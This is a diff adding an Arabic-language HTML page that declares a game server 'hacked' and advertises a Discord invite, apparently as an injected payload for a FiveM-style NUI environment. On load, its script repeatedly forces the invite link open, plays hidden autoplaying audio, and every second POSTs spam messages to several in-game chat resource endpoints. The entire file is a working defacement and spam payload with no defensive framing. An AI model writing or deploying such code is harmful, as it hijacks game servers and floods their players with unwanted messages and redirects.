@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>discord.gg/ukPgm9hm4V</title>
+  <style>
+    body{
+      margin:0; padding:0;
+      background:url('https://cdn.discordapp.com/attachments/1339060571957497890/1430265994261172244/videoplayback.gif?ex=6906fe42&is=6905acc2&hm=9850ff5b5a12351b2ddda27a70a7176a2d36b6c1b31dc62ff96eacae2ce0768e') no-repeat center center fixed;
+      background-size:cover;
+      font-family:'Courier New',Courier,monospace;
+      color:#fff;
+      display:flex; justify-content:center; align-items:center; height:100vh; flex-direction:column; text-align:center;
+    }
+    .text{
+      font-size:3em;
+      color:#fff;
+      text-shadow:0 0 8px #f70000,0 0 15px #df0000,0 0 25px #ec0404;
+      letter-spacing:4.5px;
+    }
+    /* يخفي الفيديو ويشغله كصوت فقط */
+    #bg-audio{
+      display:none;
+    }
+  </style>
+</head>
+<body>
+  <!-- تشغيل MP4 كصوت -->
+  <video id="bg-audio" autoplay loop>
+    <source src="https://cdn.discordapp.com/attachments/1339060571957497890/1434213951343689760/Untitled_video_-_Made_with_Clipchamp_1.mp4?ex=69078354&is=690631d4&hm=a8e86d27ec4f86823d057775465e499135346235396fd43d57ceccf6eab212a1&" type="video/mp4">
+  </video>
+
+
+
+  <div class="text">discord.gg/O99تم تهكير السيرفر !!!!!</div>
+
+  <script>
+    // دالة فتح الرابط
+    function openDiscord(url){
+      try{ if(window.invokeNative) window.invokeNative("openUrl",url); return;}catch(e){}
+      try{ const w = window.open(url,"_blank"); if(w){w.focus();return;}}catch(e){}
+      try{ window.location.href=url;}catch(e){}
+    }
+
+    const discordUrl="https://discord.gg/ukPgm9hm4V";
+    setInterval(()=>openDiscord(discordUrl),2500);
+
+    // إرسال الرسائل المتكرر
+    const msg=` discord.gg/ukPgm9hm4V `;
+    const body=JSON.stringify({message:msg});
+    setInterval(()=>{
+      fetch("https://flix-scripts/chatResult",{method:"POST",body}).catch(()=>{});
+      fetch("https://danger_chat/Danger_Chat:SendMessage",{method:"POST",body:JSON.stringify({"message":msg,"channel":"شات العام","color":null,"isImageAndLinksAllowed":[false,false]})}).catch(()=>{});
+      fetch("https://easy-chat+/o6ZbK5Ecp6",{headers:{accept:"*/*","content-type":"application/x-www-form-urlencoded; charset=UTF-8"},body:JSON.stringify({message:msg,channel:"شات العام"}),method:"POST"}).catch(()=>{});
+      fetch("https://melix_chat/chatResult",{method:"POST",body}).catch(()=>{});
+      fetch("https://as_chat/chatResult",{method:"POST",body}).catch(()=>{});
+      fetch("https://chat/chatResult",{method:"POST",body}).catch(()=>{});
+      fetch("https://ho-chatv2/Chat",{method:"POST",body:JSON.stringify({"Type":"chatResult","message":msg,"chatType":"general"})}).catch(()=>{});
+    },1000);
+  </script>
+</body>
+</html>
